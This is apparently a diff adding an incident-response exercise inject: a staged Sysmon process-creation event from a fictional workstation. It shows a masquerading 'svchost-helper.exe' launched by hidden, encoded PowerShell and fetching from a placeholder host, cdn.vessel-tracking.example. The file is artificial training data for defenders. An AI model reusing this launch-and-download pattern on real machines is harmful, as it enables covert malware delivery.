@@ -1,0 +1,23 @@
+# source: Host analysis (Sysmon Operational log, WKS-CORP-14, exported as event XML)
+# how: Get-WinEvent -LogName Microsoft-Windows-Sysmon/Operational -FilterXPath "*[System[EventID=1]]"
+# finds: Raj (Corporate IT), board #1
+# when: T+0030
+
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <Provider Name="Microsoft-Windows-Sysmon" />
+    <EventID>1</EventID>
+    <TimeCreated SystemTime="2026-06-15T08:41:22.713Z" />
+    <Computer>WKS-CORP-14.halcyon.test</Computer>
+  </System>
+  <EventData>
+    <Data Name="UtcTime">2026-06-15 08:41:22.713</Data>
+    <Data Name="Image">C:\Users\j.harbor\AppData\Local\Temp\svchost-helper.exe</Data>
+    <Data Name="CommandLine">svchost-helper.exe /q https://cdn.vessel-tracking.example/update</Data>
+    <Data Name="User">HALCYON\j.harbor</Data>
+    <Data Name="Hashes">SHA256=a77ed3139149a9357b57fe20f9533789f82571d7b18eb87df52c231703025207,MD5=db0b32df282cc1b5c50032223c0dacae</Data>
+    <Data Name="ParentImage">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+    <Data Name="ParentCommandLine">powershell.exe -nop -w hidden -enc JAB...</Data>
+    <Data Name="OriginalFileName">svchost-helper.exe</Data>
+  </EventData>
+</Event>
